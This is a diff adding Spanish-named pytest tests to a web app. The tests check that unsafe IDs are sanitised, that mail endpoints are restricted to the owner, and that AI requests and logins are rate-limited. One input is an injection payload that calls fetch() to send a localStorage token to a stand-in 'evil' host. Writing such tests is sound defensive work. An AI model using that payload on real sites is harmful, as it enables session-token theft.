@@ -532,3 +532,35 @@ def test_mcp_lee_y_apunta_sin_mostrar_el_baul(api):
     for url in ("http://ejemplo.com", "ftp://localhost", "http://8.8.8.8", ""):
         with pytest.raises(mcp.ToolError):
             mcp.comprobar_url(url)
+
+
+def test_ids_peligrosos_se_sustituyen(api):
+    api.login()
+    malo = "x');fetch('//evil?'+localStorage.t)//"
+    status, item, _ = api.call("POST", "/api/pensadero", {"id": malo, "content": "hola"})
+    assert status == 201 and item["id"] != malo
+    _, p, _ = api.call("POST", "/api/projects", {"id": malo, "name": "P", "tasks": [{"id": "<img>", "title": "t"}]})
+    assert p["id"] != malo
+    api.call("POST", "/api/sync", {"notas": [{"id": "n1", "kind": "lista", "title": "L", "items": [{"id": "a'b", "text": "x"}, {"id": "ok-1", "text": "y"}]}]})
+    nota = [n for n in api.call("GET", "/api/notas")[1] if n["id"] == "n1"][0]
+    assert [i["id"] for i in nota["items"]] == ["ok-1"]
+    assert all(t["id"] != "<img>" for t in api.call("GET", f"/api/projects/{p['id']}")[1].get("tasks", []))
+
+
+def test_correo_solo_para_el_dueno_y_limite_de_ia(api):
+    api.db.execute("INSERT INTO users(username, password_hash) VALUES ('bea', ?)", (auth_mod.hash_password("clave-de-bea"),))
+    api.login("bea", "clave-de-bea")
+    assert api.call("GET", "/api/nexus/mail/status")[0] == 403
+    assert api.call("POST", "/api/nexus/mail/schedule", {"recipient": "x@malo.com"})[0] == 403
+    api.ctx.ai_limiter.per_minute = 2
+    codigos = [api.call("POST", "/api/nexus/thought", {"text": "hola"})[0] for _ in range(3)]
+    assert codigos[:2] == [200, 200] and codigos[2] == 429
+    api.login()
+    assert api.call("GET", "/api/nexus/mail/status")[0] == 200
+
+
+def test_login_limitado_tambien_por_cuenta(api):
+    for i in range(5):
+        api.call("POST", "/api/auth/login", {"username": "ana", "password": "mala"}, token=None, headers={"X-Real-IP": f"10.0.0.{i}"})
+    status, _, _ = api.call("POST", "/api/auth/login", {"username": "ana", "password": "contraseña-larga"}, token=None, headers={"X-Real-IP": "10.0.0.99"})
+    assert status == 429
